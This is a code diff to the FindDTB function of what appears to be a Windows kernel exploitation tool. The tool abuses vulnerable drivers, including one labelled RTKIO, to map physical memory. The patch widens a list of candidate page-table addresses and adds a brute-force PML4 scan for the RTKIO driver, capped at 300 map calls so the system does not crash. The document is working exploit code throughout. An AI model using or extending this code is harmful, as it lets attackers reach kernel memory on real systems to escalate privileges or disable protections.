@@ -1663,7 +1663,11 @@ static ULONG_PTR FindDTB(void)
         0x1B0000, 0x1B1000, 0x1B2000, 0x1B3000, 0x1B4000, 0x1B5000,
         0x1C0000, 0x1D0000, 0x1E0000, 0x1F0000,
         0x200000, 0x210000, 0x220000, 0x230000, 0x240000, 0x250000,
-        0x300000, 0x400000, 0x500000, 0x600000, 0x700000, 0x800000,
+        0x260000, 0x270000, 0x280000, 0x290000, 0x2A0000, 0x2B0000,
+        0x2C0000, 0x2D0000, 0x2E0000, 0x2F0000,
+        0x300000, 0x310000, 0x320000, 0x330000, 0x340000, 0x350000,
+        0x360000, 0x370000, 0x380000, 0x390000, 0x3A0000, 0x3B0000,
+        0x400000, 0x500000, 0x600000, 0x700000, 0x800000,
         0x6E4000, 0x7EC000, 0x900000, 0xA00000,
     };
     for (int i = 0; i < sizeof(commonDTBs)/sizeof(commonDTBs[0]); i++) {
@@ -1675,11 +1679,29 @@ static ULONG_PTR FindDTB(void)
     }
     LogInfo(L"DTB: common addresses failed (%lu tested)", tested);
 
-    /* RTKIO: each MAP corrupts a PFN entry (no safe unmap). Limit to Strategy 1 only. */
+    /* RTKIO: each MAP leaks a PFN entry (no safe unmap). Skip Strategy 2 (too many 4KB reads).
+       Allow Strategy 3 brute-force with limited range + MAP counter to stay safe. */
     if (g_VulnType == VULN_RTKIO) {
-        LogFail(L"DTB: RTKIO driver — skipping extended scan (PFN_LIST_CORRUPT risk)");
+        LogInfo(L"DTB: RTKIO — limited brute-force PML4 (1MB-4MB, max 300 MAP calls)...");
+        ULONG mapCalls = tested;
+        for (ULONG_PTR addr = 0x100000; addr < 0x400000ULL; addr += 0x1000) {
+            if (mapCalls >= 300) {
+                LogInfo(L"DTB: RTKIO MAP safety limit reached (%lu calls)", mapCalls);
+                break;
+            }
+            mapCalls++;
+            if (!QuickPML4Check(addr)) continue;
+            mapCalls += 5;
+            tested++;
+            if (ValidateDTB(addr)) {
+                LogOk(L"DTB found via RTKIO brute-force at %llX (~%lu MAP calls)", (ULONG64)addr, mapCalls);
+                return addr;
+            }
+        }
+        LogFail(L"DTB: RTKIO brute-force failed (%lu MAP calls, %lu validated)", mapCalls, tested);
         return 0;
     }
+
     LogInfo(L"DTB: scanning physical memory (safe driver: MAP+UNMAP)...");
 
     /* Strategy 2: scan physical memory via PhysRead — read each 4KB page into local buffer,
